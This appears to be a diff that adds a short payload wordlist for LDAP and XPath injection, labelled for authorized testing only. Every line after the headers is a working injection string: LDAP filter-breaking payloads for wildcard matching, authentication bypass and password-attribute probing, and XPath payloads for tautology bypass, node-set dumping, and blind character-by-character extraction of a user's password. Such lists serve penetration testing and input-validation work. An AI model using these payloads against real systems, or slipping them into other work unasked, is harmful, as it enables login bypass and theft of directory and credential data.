@@ -1,0 +1,11 @@
+# LDAP & XPath injection (authorized testing only)
+# LDAP
+*
+*)(uid=*))(|(uid=*
+admin)(&)
+*)(|(password=*)
+# XPath
+' or '1'='1
+']|//*|//'
+' or position()=1 or '
+' or substring(//user[1]/pass,1,1)='a
